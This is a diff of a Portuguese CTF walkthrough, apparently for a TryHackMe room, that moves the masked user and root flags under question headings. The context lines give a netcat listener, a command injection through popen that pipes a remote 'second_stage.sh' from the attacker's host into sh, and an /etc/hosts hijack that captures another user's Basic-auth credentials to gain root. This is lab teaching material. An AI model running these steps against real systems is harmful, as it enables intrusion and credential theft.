@@ -27,7 +27,7 @@ Faça login nessa conta e envie qualquer texto ao contador. A lista retornada pe
 ssh smokey@"$ALVO"
 ```
 
-## 2. Explorar o segundo site e obter a flag de usuário
+## Pergunta 1 - What is the user flag?
 
 O host contém outra aplicação, vinculada a `localhost:5000`, executada por `hazel`. Encaminhe essa porta pela sessão SSH:
 
@@ -50,7 +50,9 @@ nc -lvnp 4444
 
 Troque o argumento de `popen` por `curl -fsSL http://<IP_DA_KALI_NA_VPN>:8001/second_stage.sh|sh`. Faça o cadastro e acesse novamente a página que renderiza a saudação. Se `curl` não estiver no alvo, baixe o script com `wget` e depois execute-o com `sh`. O campo de cadastro pode limitar o comprimento do comando; por isso o payload principal fica no arquivo servido pela Kali. Execute apenas no alvo da sala.
 
-## 3. Observar o login interno para a flag de root
+Resposta: `THM{WaF...}`
+
+## Pergunta 2 - What is the root flag?
 
 Com acesso a `hazel`, examine os processos e o site de desenvolvimento em `8080/tcp`. A resolução de `dev_site.thm` está em `/etc/hosts`, e a conta `hazel` consegue alterar esse arquivo. A aplicação interna recebe login periódico de outro usuário. Antes de mudar o arquivo, guarde uma cópia e confirme que a Kali pode receber conexões na VPN:
 
@@ -89,12 +91,7 @@ getent hosts dev_site.thm
 
 Quando o processo enviar o login, procure a senha nos campos da requisição ou no cabeçalho de autenticação. Se o cabeçalho começar com `Basic`, decodifique localmente o valor Base64 para obter `usuário:senha`. Teste a senha na conta `root` da VM e leia `/root/root.txt`. Caso apareça um método `CONNECT`, confira o fluxo completo com `tcpdump` ou Wireshark na Kali. Se a requisição não chegar imediatamente, espere o próximo ciclo e confira a rota e a porta do listener. Restaure `/etc/hosts` usando a cópia de `/tmp` ao terminar e desligue a Lab Machine.
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the user flag? | `THM{WaF...}` |
-| 1 | 2 | What is the root flag? | `THM{M1n...}` |
+Resposta: `THM{M1n...}`
 
 ## Arquivos auxiliares
 
